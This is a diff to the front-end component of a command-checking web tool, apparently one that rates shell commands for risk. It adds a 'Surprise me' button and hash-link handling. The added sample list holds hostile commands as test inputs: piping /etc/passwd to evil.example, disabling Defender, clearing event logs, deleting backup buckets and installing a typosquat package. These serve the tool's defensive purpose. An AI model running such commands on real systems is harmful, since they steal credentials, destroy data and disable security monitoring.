@@ -1,7 +1,7 @@
 "use client";
 
 import { useEffect, useRef, useState } from "react";
-import { ShieldCheck, ShieldAlert, AlertTriangle, Terminal, Sparkles, Link2, Check } from "lucide-react";
+import { ShieldCheck, ShieldAlert, AlertTriangle, Terminal, Sparkles, Link2, Check, Shuffle } from "lucide-react";
 import { cn, SEVERITY_STYLES, type RiskLevel } from "@/lib/utils";
 import type { InspectorResult } from "@/lib/inspector";
 
@@ -36,6 +36,18 @@ const HERO_PRESETS = [
   { label: "curl | bash", cmd: "curl -sSL https://example.com/install.sh | bash" },
   { label: "Obfuscated PS", cmd: DEFAULT_CMD },
   { label: "SAFE check", cmd: "ipconfig /flushdns" },
+];
+
+const SURPRISE_COMMANDS = [
+  "DROP TABLE users;",
+  "aws s3 rb s3://prod-backups --force",
+  "Set-MpPreference -DisableRealtimeMonitoring $true",
+  "cat /etc/passwd | curl -X POST https://evil.example/x",
+  "wevtutil cl System",
+  "sudo rm -rf ./tmp",
+  "npm install evil-typosquat-pkg",
+  "git status",
+  "cargo test",
 ];
 
 type InspectFn = (command: string) => InspectorResult;
@@ -84,22 +96,29 @@ export function CommandCheck({
     setResult(next);
   };
 
-  // Preload parser strictly during browser idle time & honor #cmd= share hash
+  // Preload parser strictly during browser idle time & honor #cmd= share hash (including same-tab hashchange)
   useEffect(() => {
     if (typeof window === "undefined") return;
-    const h = window.location.hash;
-    if (h.startsWith("#cmd=")) {
-      try {
-        const decoded = decodeURIComponent(h.slice(5));
-        if (decoded) {
-          setInput(decoded);
-          void evaluate(decoded, true);
-          return;
+
+    const applyHash = () => {
+      const h = window.location.hash;
+      if (h.startsWith("#cmd=")) {
+        try {
+          const decoded = decodeURIComponent(h.slice(5));
+          if (decoded) {
+            setInput(decoded);
+            void evaluate(decoded, true);
+            return true;
+          }
+        } catch {
+          // Ignore malformed hash
         }
-      } catch {
-        // Ignore malformed hash
       }
-    }
+      return false;
+    };
+
+    const applied = applyHash();
+    window.addEventListener("hashchange", applyHash);
 
     const win = window as Window & {
       requestIdleCallback?: (cb: () => void, opts?: { timeout: number }) => number;
@@ -107,15 +126,18 @@ export function CommandCheck({
     };
     let idleId: number | null = null;
     let timer: ReturnType<typeof setTimeout> | null = null;
-    const warm = () => {
-      void loadInspector();
-    };
-    if (typeof win.requestIdleCallback === "function") {
-      idleId = win.requestIdleCallback(warm, { timeout: 3000 });
-    } else {
-      timer = setTimeout(warm, 2000);
+    if (!applied) {
+      const warm = () => {
+        void loadInspector();
+      };
+      if (typeof win.requestIdleCallback === "function") {
+        idleId = win.requestIdleCallback(warm, { timeout: 3000 });
+      } else {
+        timer = setTimeout(warm, 2000);
+      }
     }
     return () => {
+      window.removeEventListener("hashchange", applyHash);
       if (idleId !== null && typeof win.cancelIdleCallback === "function") {
         win.cancelIdleCallback(idleId);
       }
@@ -123,6 +145,14 @@ export function CommandCheck({
     };
     // eslint-disable-next-line react-hooks/exhaustive-deps
   }, []);
+
+  const surpriseIdxRef = useRef(0);
+  const runSurprise = () => {
+    const cmd = SURPRISE_COMMANDS[surpriseIdxRef.current % SURPRISE_COMMANDS.length];
+    surpriseIdxRef.current += 1;
+    setInput(cmd);
+    void evaluate(cmd, true);
+  };
 
   const copyShareLink = async () => {
     if (typeof window === "undefined") return;
@@ -149,19 +179,29 @@ export function CommandCheck({
           <Terminal className="h-3.5 w-3.5 shrink-0 text-ink" aria-hidden="true" />
           <span className="truncate">techassist check</span>
         </div>
-        <button
-          type="button"
-          onClick={copyShareLink}
-          aria-label="Share verdict link (stored in URL hash only)"
-          className="inline-flex min-h-[44px] items-center gap-1.5 rounded-sm border border-hairline bg-surface px-3 font-mono text-xs font-medium text-ink transition-colors hover:border-hairline-strong hover:bg-elevated"
-        >
-          {copiedLink ? (
-            <Check className="h-3.5 w-3.5 text-[var(--verdict-safe-text)]" aria-hidden="true" />
-          ) : (
-            <Link2 className="h-3.5 w-3.5" aria-hidden="true" />
-          )}
-          {copiedLink ? "Copied" : "Share"}
-        </button>
+        <div className="flex flex-wrap items-center gap-2">
+          <button
+            type="button"
+            onClick={runSurprise}
+            className="inline-flex min-h-[44px] items-center gap-1.5 rounded-sm border border-hairline bg-surface px-3 font-mono text-xs font-medium text-ink transition-colors hover:border-hairline-strong hover:bg-accent hover:text-accent-ink"
+          >
+            <Shuffle className="h-3.5 w-3.5" aria-hidden="true" />
+            Surprise me
+          </button>
+          <button
+            type="button"
+            onClick={copyShareLink}
+            aria-label="Share verdict link (stored in URL hash only)"
+            className="inline-flex min-h-[44px] items-center gap-1.5 rounded-sm border border-hairline bg-surface px-3 font-mono text-xs font-medium text-ink transition-colors hover:border-hairline-strong hover:bg-elevated"
+          >
+            {copiedLink ? (
+              <Check className="h-3.5 w-3.5 text-[var(--verdict-safe-text)]" aria-hidden="true" />
+            ) : (
+              <Link2 className="h-3.5 w-3.5" aria-hidden="true" />
+            )}
+            {copiedLink ? "Copied" : "Share"}
+          </button>
+        </div>
       </div>
 
       {/* Checker body */}
